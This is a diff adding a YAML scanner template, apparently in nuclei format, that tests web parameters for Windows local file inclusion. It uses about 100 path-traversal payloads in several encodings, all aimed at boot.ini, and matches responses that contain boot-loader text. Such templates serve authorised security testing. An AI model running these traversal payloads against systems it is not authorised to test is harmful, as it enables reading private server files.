@@ -1,0 +1,122 @@
+id: jaeles-lfi-windows
+name: LFI on Windows
+severity: high
+tags:
+- common
+- lfi
+- jaeles
+info:
+  imported-from: jaeles
+requests:
+- method: GET
+  path:
+  - /{{payload}}
+  - /?id={{payload}}
+  - /?q={{payload}}
+  - /?url={{payload}}
+  - /?page={{payload}}
+  - /?file={{payload}}
+  - /?path={{payload}}
+  - /?search={{payload}}
+  - /?redirect={{payload}}
+  - /?next={{payload}}
+  - /?lang={{payload}}
+  attack: batteringram
+  payloads:
+    payload:
+    - ../boot.ini
+    - ../../boot.ini
+    - ../../../boot.ini
+    - ../../../../boot.ini
+    - ../../../../../boot.ini
+    - ../../../../../../boot.ini
+    - ../../../../../../../boot.ini
+    - ../../../../../../../../boot.ini
+    - ..%2fboot.ini
+    - ..%2f..%2fboot.ini
+    - ..%2f..%2f..%2fboot.ini
+    - ..%2f..%2f..%2f..%2fboot.ini
+    - ..%2f..%2f..%2f..%2f..%2fboot.ini
+    - ..%2f..%2f..%2f..%2f..%2f..%2fboot.ini
+    - ..%2f..%2f..%2f..%2f..%2f..%2f..%2fboot.ini
+    - ..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fboot.ini
+    - '%2e%2e/boot.ini'
+    - '%2e%2e/%2e%2e/boot.ini'
+    - '%2e%2e/%2e%2e/%2e%2e/boot.ini'
+    - '%2e%2e/%2e%2e/%2e%2e/%2e%2e/boot.ini'
+    - '%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/boot.ini'
+    - '%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/boot.ini'
+    - '%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/boot.ini'
+    - '%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/boot.ini'
+    - '%2e%2e%2fboot.ini'
+    - '%2e%2e%2f%2e%2e%2fboot.ini'
+    - '%2e%2e%2f%2e%2e%2f%2e%2e%2fboot.ini'
+    - '%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fboot.ini'
+    - '%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fboot.ini'
+    - '%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fboot.ini'
+    - '%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fboot.ini'
+    - '%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fboot.ini'
+    - ..%252fboot.ini
+    - ..%252f..%252fboot.ini
+    - ..%252f..%252f..%252fboot.ini
+    - ..%252f..%252f..%252f..%252fboot.ini
+    - ..%252f..%252f..%252f..%252f..%252fboot.ini
+    - ..%252f..%252f..%252f..%252f..%252f..%252fboot.ini
+    - ..%252f..%252f..%252f..%252f..%252f..%252f..%252fboot.ini
+    - ..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252fboot.ini
+    - '%252e%252e/boot.ini'
+    - '%252e%252e/%252e%252e/boot.ini'
+    - '%252e%252e/%252e%252e/%252e%252e/boot.ini'
+    - '%252e%252e/%252e%252e/%252e%252e/%252e%252e/boot.ini'
+    - '%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/boot.ini'
+    - '%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/boot.ini'
+    - '%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/boot.ini'
+    - '%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/boot.ini'
+    - '%252e%252e%252fboot.ini'
+    - '%252e%252e%252f%252e%252e%252fboot.ini'
+    - '%252e%252e%252f%252e%252e%252f%252e%252e%252fboot.ini'
+    - '%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252fboot.ini'
+    - '%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252fboot.ini'
+    - '%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252fboot.ini'
+    - '%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252fboot.ini'
+    - '%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252fboot.ini'
+    - ..\boot.ini
+    - ..\..\boot.ini
+    - ..\..\..\boot.ini
+    - ..\..\..\..\boot.ini
+    - ..\..\..\..\..\boot.ini
+    - ..\..\..\..\..\..\boot.ini
+    - ..\..\..\..\..\..\..\boot.ini
+    - ..\..\..\..\..\..\..\..\boot.ini
+    - ..%255cboot.ini
+    - ..%255c..%255cboot.ini
+    - ..%255c..%255c..%255cboot.ini
+    - ..%255c..%255c..%255c..%255cboot.ini
+    - ..%255c..%255c..%255c..%255c..%255cboot.ini
+    - ..%255c..%255c..%255c..%255c..%255c..%255cboot.ini
+    - ..%255c..%255c..%255c..%255c..%255c..%255c..%255cboot.ini
+    - ..%255c..%255c..%255c..%255c..%255c..%255c..%255c..%255cboot.ini
+    - '%252e%252e\boot.ini'
+    - '%252e%252e\%252e%252e\boot.ini..%5cboot.ini'
+    - ..%5c..%5cboot.ini
+    - ..%5c..%5c..%5cboot.ini
+    - ..%5c..%5c..%5c..%5cboot.ini
+    - ..%5c..%5c..%5c..%5c..%5cboot.ini
+    - ..%5c..%5c..%5c..%5c..%5c..%5cboot.ini
+    - ..%5c..%5c..%5c..%5c..%5c..%5c..%5cboot.ini
+    - ..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5cboot.ini
+    - '%2e%2e\boot.ini'
+    - '%2e%2e\%2e%2e\boot.ini'
+    - '%2e%2e\%2e%2e\%2e%2e\boot.ini'
+    - '%2e%2e\%2e%2e\%2e%2e\%2e%2e\boot.ini'
+    - '%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\boot.ini'
+    - '%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\boot.ini'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    dsl:
+    - (regex("for 16-bit app support|boot loader", header) || regex("for 16-bit app support|boot loader", body))
